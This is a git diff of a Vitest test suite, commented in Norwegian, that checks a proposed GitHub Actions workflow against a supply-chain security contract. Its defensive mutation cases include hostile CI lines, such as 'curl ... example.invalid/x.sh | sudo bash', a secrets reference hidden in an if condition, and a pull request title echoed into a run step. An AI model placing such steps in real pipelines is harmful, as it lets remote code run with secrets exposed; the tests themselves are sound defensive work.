@@ -1,9 +1,9 @@
-import { readdirSync, readFileSync } from "node:fs";
+import { existsSync, readdirSync, readFileSync } from "node:fs";
 import { dirname, join, resolve } from "node:path";
 import { fileURLToPath } from "node:url";
 import { describe, expect, it } from "vitest";
 import { loadManifest } from "../lib/manifest.mjs";
-import { proposalState } from "../lib/ci-proposal.mjs";
+import { proposalState, renderProposal } from "../lib/ci-proposal.mjs";
 import { checkWorkflowContract, gitleaksInstallRun, githubTreeProblems, stepsAgainstReal } from "../lib/workflow.mjs";
 import { sub } from "./helpers.mjs";
 
@@ -11,13 +11,19 @@ import { sub } from "./helpers.mjs";
  * WP-OPS2b (B3): arbeidsflyt-kontrakten. Lead-valg (OPS2b pkt 2): `ci.yml` er KUN et forslag (`ops/ci/ci.yml.proposed`); den ekte `.github/workflows/ci.yml` er uendret.
  * Vakten leser tekst linje for linje (ingen YAML-avhengighet), validerer forslaget (eller den ekte filen hvis eieren har tatt forslaget i bruk), og viser at den ekte filen er uendret ved at forslaget er
  * NØYAKTIG det generatoren lager av den. Hver egenskap har en negativ test: en mutert kopi av forslaget må gi nettopp den feilkoden.
+ *
+ * To tilstander, begge støttet: (1) `ci.yml` er fortsatt dagens fil (byte-lik fixtures/ci.pre-ops2b.yml) og forslagsfila er `current`; (2) eieren har kopiert forslaget til `ci.yml` (`ADOPTED`): da må
+ * selve `ci.yml` oppfylle hele kontrakten. Alle de andre testene bruker FRYSTE inndata (`REAL` = fixturen, `PROPOSAL` = det generatoren lager av den med dagens manifest og pinner) og er uavhengige av tilstanden.
  */
 const ROOT = resolve(dirname(fileURLToPath(import.meta.url)), "..", "..", "..");
 const read = (rel) => readFileSync(join(ROOT, rel), "utf8");
 const manifest = loadManifest(join(ROOT, "config/ci/gates.json"));
 const pins = JSON.parse(read("config/ci/pins.json"));
-const REAL = read(".github/workflows/ci.yml");
-const PROPOSAL = read("ops/ci/ci.yml.proposed");
+const LIVE = read(".github/workflows/ci.yml");
+const REAL = read("ops/ci/test/fixtures/ci.pre-ops2b.yml");
+const PROPOSAL_FILE = existsSync(join(ROOT, "ops/ci/ci.yml.proposed")) ? read("ops/ci/ci.yml.proposed") : null;
+const PROPOSAL = renderProposal(REAL, manifest, pins);
+const ADOPTED = LIVE !== REAL;
 const problemsOf = (text) => checkWorkflowContract(text, { manifest, pins });
 
 const CK = pins.actions["actions/checkout"].sha;
@@ -30,33 +36,37 @@ const LINT = "      - name: Lint\n        run: pnpm ci:gates --only lint\n\n";
 const TYPECHECK = "      - name: Typecheck\n        run: pnpm ci:gates --only typecheck\n\n";
 
 describe("kontrakten: forslaget og den ekte filen", () => {
-  const state = proposalState(REAL, PROPOSAL, manifest, pins);
-
-  it("forslaget oppfyller hele kontrakten (ingen brudd)", () => {
+  it("forslaget (generert av ci.yml slik den var før WP-OPS2b, med dagens manifest og pinner) oppfyller hele kontrakten (ingen brudd)", () => {
     expect(problemsOf(PROPOSAL)).toEqual([]);
   });
 
-  it("forslaget er NØYAKTIG det generatoren lager av dagens ci.yml (eller eieren har tatt det i bruk): aldri foreldet", () => {
-    expect(["current", "adopted"], "regenerer med: node ops/ci/propose-ci.mjs --write").toContain(state);
+  it.skipIf(ADOPTED)("den innsjekkede forslagsfila er NØYAKTIG det generatoren lager av dagens ci.yml: aldri foreldet", () => {
+    expect(PROPOSAL_FILE, "regenerer med: node ops/ci/propose-ci.mjs --write").toBe(PROPOSAL);
+    expect(proposalState(LIVE, PROPOSAL_FILE, manifest, pins)).toBe("current");
   });
 
-  it("den ekte ci.yml er uendret: fortsatt flytende @v4, ingen timeout, ingen portsteg (med mindre forslaget er tatt i bruk)", () => {
-    if (state === "adopted") {
-      expect(problemsOf(REAL)).toEqual([]);
-      return;
-    }
-    expect(REAL).toContain("actions/checkout@v4");
-    expect(REAL).not.toContain("timeout-minutes");
-    expect(REAL).not.toContain("ci:gates");
-    expect(REAL).not.toContain("persist-credentials");
+  it.skipIf(ADOPTED)("den ekte ci.yml er uendret: byte-lik fixturen fra før WP-OPS2b, fortsatt flytende @v4, ingen timeout, ingen portsteg", () => {
+    expect(LIVE).toBe(REAL);
+    expect(LIVE).toContain("actions/checkout@v4");
+    expect(LIVE).not.toContain("timeout-minutes");
+    expect(LIVE).not.toContain("ci:gates");
+    expect(LIVE).not.toContain("persist-credentials");
+    expect(LIVE.split("\n")).toHaveLength(111);
+    expect(problemsOf(LIVE).length).toBeGreaterThan(10);
+  });
+
+  it.runIf(ADOPTED)("eieren har tatt forslaget i bruk: selve ci.yml oppfyller hele kontrakten (ingen brudd)", () => {
+    expect(problemsOf(LIVE), "ci.yml avviker fra kontrakten; se koden i listen").toEqual([]);
+  });
+
+  it("forslag = ci.yml fra før WP-OPS2b + nøyaktig de nye stegene (ingenting droppet, ingenting annet lagt til)", () => {
+    expect(stepsAgainstReal(REAL, PROPOSAL, manifest)).toEqual([]);
+  });
+
+  it("fixturen er ikke tom og ikke forslaget selv (ellers er alle testene under meningsløse)", () => {
     expect(REAL.split("\n")).toHaveLength(111);
+    expect(REAL).not.toBe(PROPOSAL);
     expect(problemsOf(REAL).length).toBeGreaterThan(10);
-  });
-
-  it("forslag = dagens ci.yml + nøyaktig de nye stegene (ingenting droppet, ingenting annet lagt til)", () => {
-    // Når eieren har tatt forslaget i bruk (state adopted) finnes det ikke lenger en «dagens ci.yml» å sammenligne mot; da er likheten selv beviset.
-    if (state === "adopted") expect(REAL).toBe(PROPOSAL);
-    else expect(stepsAgainstReal(REAL, PROPOSAL, manifest)).toEqual([]);
   });
 
   it(".github/ inneholder kun workflows/ci.yml (ingen andre arbeidsflyter, ingen CODEOWNERS, ingen handlinger)", () => {
@@ -140,6 +150,7 @@ describe("kontrakten: hver egenskap har en negativ test (mutert kopi av forslage
     ["pinnen avviker fra pins.json", (t) => sub(t, CK, flipLast(CK)), ["uses_pin_mismatch:actions/checkout"]],
     ["pinnen er 39 tegn", (t) => sub(t, `@${CK} #`, `@${CK.slice(0, 39)} #`), ["uses_not_pinned:actions/checkout"]],
     ["pinnen er stor bokstav", (t) => sub(t, `@${CK} #`, `@${CK.toUpperCase()} #`), ["uses_not_pinned:actions/checkout"]],
+    ["pinnen er 41 tegn (en gyldig pinne med noe hengende etter)", (t) => sub(t, `@${CK} #`, `@${CK}0 #`), ["uses_not_pinned:actions/checkout"]],
     ["feil versjonskommentar", (t) => sub(t, "# v4.4.0", "# v4.3.9"), ["uses_version_comment:actions/checkout"]],
     ["versjonskommentar mangler", (t) => sub(t, `actions/setup-node@${NODE} # v4.4.0`, `actions/setup-node@${NODE}`), ["uses_version_comment:actions/setup-node"]],
     ["ny tredjepartshandling (cache)", (t) => sub(t, "      - name: Install\n", `      - uses: actions/cache@${"a".repeat(40)} # v4.0.0\n\n      - name: Install\n`), ["uses_unknown_action:actions/cache"]],
@@ -152,6 +163,7 @@ describe("kontrakten: hver egenskap har en negativ test (mutert kopi av forslage
     ["fetch-depth mangler (gitleaks)", (t) => sub(t, "          fetch-depth: 0\n", "", 1), ["checkout_fetch_depth:gitleaks"]],
     ["fetch-depth mangler (build-test)", (t) => sub(t, "          fetch-depth: 0\n", ""), ["checkout_fetch_depth:build-test"]],
     ["secrets i if", (t) => sub(t, "        if: github.event_name == 'pull_request'\n", "        if: github.event_name == 'pull_request' && secrets.TOKEN != ''\n"), ["forbidden_secrets", "gate_if:dependency-check"]],
+    ["secrets med hakeparentes i if (ingen ${{ som avslører den)", (t) => sub(t, "        if: github.event_name == 'pull_request'\n", "        if: github.event_name == 'pull_request' && secrets['TOKEN'] != ''\n"), ["forbidden_secrets", "gate_if:dependency-check"]],
     ["secrets i env", (t) => sub(t, "          JARVIS_CI_BASE_REF: origin/${{ github.base_ref }}\n", "          JARVIS_CI_BASE_REF: origin/${{ github.base_ref }}\n          TOKEN: ${{ secrets.TOKEN }}\n"), ["forbidden_secrets", "gate_env:dependency-check", "expression_not_allowed"]],
     ["hendelsesnyttelast i run", (t) => sub(t, "        run: pnpm ci:gates --only lint", '        run: echo "${{ github.event.pull_request.title }}"'), ["run_expression:build-test", "forbidden_event_payload", "run_not_allowed:build-test", "gate_missing:lint"]],
     ["uttrykk i run", (t) => sub(t, "        run: pnpm ci:gates --only typecheck", "        run: pnpm ci:gates --only ${{ matrix.x }}"), ["run_expression:build-test", "gate_call_malformed:build-test", "gate_missing:typecheck"]],
@@ -177,6 +189,7 @@ describe("kontrakten: hver egenskap har en negativ test (mutert kopi av forslage
     ["gitleaks med annen URL", (t) => sub(t, "releases/download/v8.24.3/", "releases/download/v8.24.4/"), ["download_not_pinned:gitleaks", "run_not_allowed:gitleaks"]],
     ["curl uten -f", (t) => sub(t, "curl -fsSL --retry 3", "curl -sSL --retry 3"), ["download_curl_not_fail:gitleaks", "run_not_allowed:gitleaks"]],
     ["nedlasting rørt til skall", (t) => sub(t, '          chmod +x "$RUNNER_TEMP/bin/gitleaks"\n', '          chmod +x "$RUNNER_TEMP/bin/gitleaks"\n          curl -fsSL https://example.invalid/x.sh | sh\n'), ["download_piped_to_shell:gitleaks", "run_not_allowed:gitleaks"]],
+    ["nedlasting rørt til skall via sudo", (t) => sub(t, '          chmod +x "$RUNNER_TEMP/bin/gitleaks"\n', '          chmod +x "$RUNNER_TEMP/bin/gitleaks"\n          curl -fsSL https://example.invalid/x.sh | sudo bash\n'), ["download_piped_to_shell:gitleaks", "run_not_allowed:gitleaks"]],
     ["gitleaks-steget under et annet navn", (t) => sub(t, "      - name: Install gitleaks\n", "      - name: Fetch gitleaks\n"), ["run_not_allowed:gitleaks"]],
     ["gitleaks-nedlasting i en annen jobb", (t) => sub(t, "      - name: Install\n        run: pnpm install --frozen-lockfile\n", `      - name: Install\n        run: |\n${gitleaksInstallRun(pins).split("\n").map((l) => `          ${l}`).join("\n")}\n`), ["run_not_allowed:build-test"]],
     ["ukjent steg-nøkkel (continue-on-error)", (t) => sub(t, "      - name: Install\n        run: pnpm install --frozen-lockfile\n", "      - name: Install\n        continue-on-error: true\n        run: pnpm install --frozen-lockfile\n"), ["step_key_not_allowed:build-test"]],
@@ -184,6 +197,8 @@ describe("kontrakten: hver egenskap har en negativ test (mutert kopi av forslage
     ["steg med både uses og run", (t) => sub(t, "      - name: Install\n        run: pnpm install --frozen-lockfile\n", `      - name: Install\n        uses: actions/checkout@${CK} # v4.4.0\n        run: pnpm install --frozen-lockfile\n`), ["step_needs_uses_xor_run:build-test"]],
     ["if på et vanlig steg", (t) => sub(t, "      - name: Install\n        run: pnpm install --frozen-lockfile\n", "      - name: Install\n        if: always()\n        run: pnpm install --frozen-lockfile\n"), ["step_if_not_allowed:build-test"]],
     ["env på et vanlig steg", (t) => sub(t, "      - name: Install\n        run: pnpm install --frozen-lockfile\n", "      - name: Install\n        env:\n          X: 1\n        run: pnpm install --frozen-lockfile\n"), ["step_env_not_allowed:build-test"]],
+    ["if på et uses-steg (en betinget handling)", (t) => sub(t, `      - uses: pnpm/action-setup@${PNPM} # v4.3.0\n`, `      - uses: pnpm/action-setup@${PNPM} # v4.3.0\n        if: always()\n`), ["step_if_not_allowed:build-test"]],
+    ["env på et uses-steg", (t) => sub(t, `      - uses: pnpm/action-setup@${PNPM} # v4.3.0\n`, `      - uses: pnpm/action-setup@${PNPM} # v4.3.0\n        env:\n          X: 1\n`), ["step_env_not_allowed:build-test"]],
     ["setup-node med annen cache", (t) => sub(t, "          cache: pnpm", "          cache: npm"), ["with_not_allowed:actions/setup-node:cache"]],
     ["pnpm-oppsett med versjon", (t) => sub(t, `pnpm/action-setup@${PNPM} # v4.3.0\n\n      - uses: actions/setup-node`, `pnpm/action-setup@${PNPM} # v4.3.0\n        with:\n          version: 8\n\n      - uses: actions/setup-node`), ["with_not_allowed:pnpm/action-setup:version"]],
     ["tab-tegn", (t) => sub(t, "    runs-on: windows-latest", "\truns-on: windows-latest"), ["parse_error"]],
